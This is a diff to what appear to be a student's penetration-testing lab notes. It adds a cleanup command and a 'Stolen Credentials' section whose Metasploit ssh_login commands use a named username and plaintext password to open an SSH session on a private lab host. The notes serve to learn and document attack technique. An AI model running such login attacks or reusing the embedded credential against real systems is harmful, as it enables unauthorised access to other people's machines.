@@ -167,4 +167,26 @@ sudo dpkg -i cowsay_3.03+dfsg2-8_all.deb
 
 [Video](https://drive.google.com/file/d/1TQ8Fxi6DrlDYrysXZf5xpr85WQp_bZ62/view?usp=sharing)
 
+### Cleaning up 
+```
+sudo rm /dev/shm/runrun
+```
+<img width="505" height="73" alt="image" src="https://github.com/user-attachments/assets/f8cdbb62-857e-4239-9dd3-bfdd07f2e25e" />
+
+---
+
+# Stolen Credentials: ssh_login
+
+```
+use auxiliary/scanner/ssh/ssh_login
+show options
+set RHOSTS 192.168.77.50
+set RPORT 22
+set USERNAME tcarpenter
+set PASSWORD ChamplainPickles1
+run
+sessions
+```
+
+<img width="817" height="285" alt="image" src="https://github.com/user-attachments/assets/828008af-d71c-446e-8ba3-f1d62e028648" />
 
